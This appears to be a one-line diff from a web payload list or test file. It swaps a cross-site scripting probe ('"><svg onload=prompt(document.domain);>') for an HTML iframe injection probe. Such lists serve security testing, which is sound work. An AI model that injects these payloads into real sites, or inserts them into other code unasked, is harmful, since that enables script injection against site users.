@@ -1,1 +1,1 @@
-"><svg onload=prompt(document.domain);>
+<iframe src="https://google.com">go</iframe>``
